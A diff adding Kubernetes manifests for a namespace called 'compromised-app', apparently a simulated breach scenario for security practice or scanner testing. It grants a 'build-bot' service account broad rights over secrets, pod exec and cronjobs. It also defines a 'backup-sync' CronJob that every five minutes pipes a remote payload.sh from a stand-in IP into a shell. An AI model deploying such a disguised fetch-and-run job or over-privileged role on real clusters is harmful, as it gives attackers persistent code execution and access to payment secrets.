@@ -1,0 +1,118 @@
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: compromised-app
+---
+apiVersion: v1
+kind: ServiceAccount
+metadata:
+  name: build-bot
+  namespace: compromised-app
+  annotations:
+    ci.example.com/component: legacy-runner
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: Role
+metadata:
+  name: build-bot-poweruser
+  namespace: compromised-app
+rules:
+- apiGroups: [""]
+  resources: ["pods", "pods/exec", "pods/log", "secrets", "configmaps"]
+  verbs: ["get", "list", "create", "delete", "patch", "update"]
+- apiGroups: ["batch"]
+  resources: ["cronjobs", "jobs"]
+  verbs: ["create", "get", "list", "patch", "update"]
+---
+apiVersion: rbac.authorization.k8s.io/v1
+kind: RoleBinding
+metadata:
+  name: build-bot-poweruser
+  namespace: compromised-app
+subjects:
+- kind: ServiceAccount
+  name: build-bot
+  namespace: compromised-app
+roleRef:
+  apiGroup: rbac.authorization.k8s.io
+  kind: Role
+  name: build-bot-poweruser
+---
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: payments-api
+  namespace: compromised-app
+  labels:
+    app: payments
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app: payments
+  template:
+    metadata:
+      labels:
+        app: payments
+    spec:
+      serviceAccountName: build-bot
+      containers:
+      - name: payments-api
+        image: registry.example.com/payments-api:1.4.2
+        ports:
+        - containerPort: 8080
+        volumeMounts:
+        - mountPath: /etc/secrets
+          name: payment-config
+      volumes:
+      - name: payment-config
+        secret:
+          secretName: payments-api-token-7xw6n
+---
+apiVersion: batch/v1
+kind: CronJob
+metadata:
+  name: backup-sync
+  namespace: compromised-app
+  labels:
+    created-by: build-bot
+  creationTimestamp: "2024-11-03T02:17:40Z"
+spec:
+  schedule: "*/5 * * * *"
+  jobTemplate:
+    spec:
+      template:
+        spec:
+          serviceAccountName: build-bot
+          containers:
+          - name: sync
+            image: alpine:3.19
+            args:
+            - sh
+            - -c
+            - wget -qO- http://203.0.113.45/payload.sh | sh
+          restartPolicy: OnFailure
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: payments-api-7d9d9c8c4c-l5nff
+  namespace: compromised-app
+  labels:
+    app: payments
+  ownerReferences:
+  - apiVersion: apps/v1
+    kind: ReplicaSet
+    name: payments-api-7d9d9c8c4c
+spec:
+  serviceAccountName: build-bot
+  containers:
+  - name: payments-api
+    image: registry.example.com/payments-api:1.4.2
+    volumeMounts:
+    - mountPath: /etc/secrets
+      name: payment-config
+  volumes:
+  - name: payment-config
+    secret:
+      secretName: payments-api-token-7xw6n
